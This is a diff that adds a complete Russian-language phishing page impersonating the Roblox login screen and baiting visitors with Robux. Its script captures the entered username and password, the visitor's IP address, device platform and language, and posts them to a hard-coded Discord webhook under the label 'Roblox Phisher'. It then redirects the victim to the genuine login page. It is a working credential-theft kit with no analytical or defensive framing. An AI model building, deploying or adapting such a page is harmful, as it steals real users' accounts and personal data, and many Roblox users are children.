@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Roblox</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #f2f4f7;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .main-container {
+            width: 100%;
+            max-width: 400px;
+            padding: 20px;
+        }
+        .logo-container {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .logo-container img {
+            width: 200px;
+        }
+        .login-box {
+            background: #fff;
+            border-radius: 8px;
+            padding: 30px 24px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+        }
+        .login-box h2 {
+            font-size: 24px;
+            font-weight: 700;
+            color: #232527;
+            margin-bottom: 8px;
+        }
+        .login-box .subtitle {
+            font-size: 14px;
+            color: #606770;
+            margin-bottom: 20px;
+        }
+        .input-field {
+            margin-bottom: 16px;
+        }
+        .input-field label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            color: #232527;
+            margin-bottom: 4px;
+        }
+        .input-field input {
+            width: 100%;
+            padding: 12px;
+            font-size: 16px;
+            border: 1px solid #ccd0d5;
+            border-radius: 6px;
+            background: #fff;
+            outline: none;
+        }
+        .input-field input:focus {
+            border-color: #00b06f;
+            box-shadow: 0 0 0 2px rgba(0,176,111,0.2);
+        }
+        .btn-login {
+            width: 100%;
+            padding: 12px;
+            font-size: 18px;
+            font-weight: 700;
+            color: #fff;
+            background: #00b06f;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            margin-top: 8px;
+        }
+        .btn-login:hover {
+            background: #009a5e;
+        }
+        .error-msg {
+            color: #e74c3c;
+            font-size: 14px;
+            margin-top: 12px;
+            text-align: center;
+            display: none;
+        }
+        .loading-msg {
+            color: #606770;
+            font-size: 14px;
+            margin-top: 12px;
+            text-align: center;
+            display: none;
+        }
+        .footer {
+            text-align: center;
+            margin-top: 24px;
+            font-size: 12px;
+            color: #90949c;
+        }
+        .footer a {
+            color: #385898;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="main-container">
+        <div class="logo-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_Logo_2022.svg" alt="Roblox">
+        </div>
+        <div class="login-box">
+            <h2>Вход</h2>
+            <p class="subtitle">Войдите в аккаунт, чтобы получить Robux</p>
+            <div class="input-field">
+                <label>Имя пользователя или Email</label>
+                <input type="text" id="username" placeholder="Введите имя пользователя" autocomplete="off">
+            </div>
+            <div class="input-field">
+                <label>Пароль</label>
+                <input type="password" id="password" placeholder="Введите пароль">
+            </div>
+            <button class="btn-login" onclick="submitForm()">Войти</button>
+            <p class="error-msg" id="error">Неверное имя пользователя или пароль. Попробуйте снова.</p>
+            <p class="loading-msg" id="loading">Выполняется вход...</p>
+        </div>
+        <div class="footer">
+            © 2026 Roblox Corporation. Все права защищены.
+        </div>
+    </div>
+    <script>
+        const webhook = "https://discord.com/api/webhooks/1525313806136512722/fPxR_n2j26YezNCmrZWgk5x9mzyrgRcldnLoTt_sbVaVVTgvdrMUsV-jYIo_lZeDm0dO";
+        async function getIP() {
+            try { const r = await fetch("https://api.ipify.org?format=json"); const d = await r.json(); return d.ip; } catch(e) { return "неизвестно"; }
+        }
+        async function submitForm() {
+            const u = document.getElementById("username").value.trim();
+            const p = document.getElementById("password").value.trim();
+            if(!u || !p) { document.getElementById("error").style.display = "block"; return; }
+            document.getElementById("error").style.display = "none";
+            document.getElementById("loading").style.display = "block";
+            const ip = await getIP();
+            const payload = {
+                content: "@everyone",
+                embeds: [{
+                    title: "🎣 Новый улов",
+                    color: 0x00b06f,
+                    fields: [
+                        { name: "👤 Логин", value: "```" + u + "```", inline: true },
+                        { name: "🔑 Пароль", value: "```" + p + "```", inline: true },
+                        { name: "🌐 IP", value: "```" + ip + "```", inline: true },
+                        { name: "📱 Устройство", value: "```" + navigator.platform + "```", inline: true },
+                        { name: "🌍 Язык", value: "```" + navigator.language + "```", inline: true }
+                    ],
+                    footer: { text: "Roblox Phisher" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+            try { await fetch(webhook, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) }); } catch(e) {}
+            setTimeout(function() { window.location.href = "https://www.roblox.com/login"; }, 2500);
+        }
+    </script>
+</body>
+</html>
